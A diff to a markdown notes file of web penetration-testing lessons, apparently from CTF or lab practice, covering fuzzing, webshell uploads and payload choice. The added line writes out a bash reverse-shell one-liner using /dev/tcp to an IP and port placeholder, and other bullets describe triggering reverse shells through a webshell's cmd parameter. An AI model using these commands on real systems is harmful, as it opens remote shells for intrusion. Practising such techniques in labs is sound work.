@@ -74,6 +74,7 @@
 - **Read the app before fuzzing.** Debug modes, includes and comments name the file worth fuzzing; backup-fuzzing random files burns time.
 - **Check the filename I request.** Asked for my test file instead of the webshell and thought the technique failed.
 - **A reverse shell is a command, not a file.** Send it as `cmd=`; uploading it only stores text.
+- **`sh -i >& /dev/tcp/...` from a webshell fails on real boxes.** `system()` runs `sh` (dash on Ubuntu), which has no `/dev/tcp` → always `bash -c 'bash -i >& /dev/tcp/IP/PORT 0>&1'`.
 - **The web runs PHP ≠ `php` exists.** `which` before picking a payload; the error itself (`bash: ...`) says which shell is there.
 - **Upload ≠ execute.** An accepted file in a storage folder is just text. Find where it lands and whether that folder runs code.
 - **Files named in a `.map` / `.DS_Store` are siblings**, not sub-folders: `app.js.map`, not `app.js/map`.
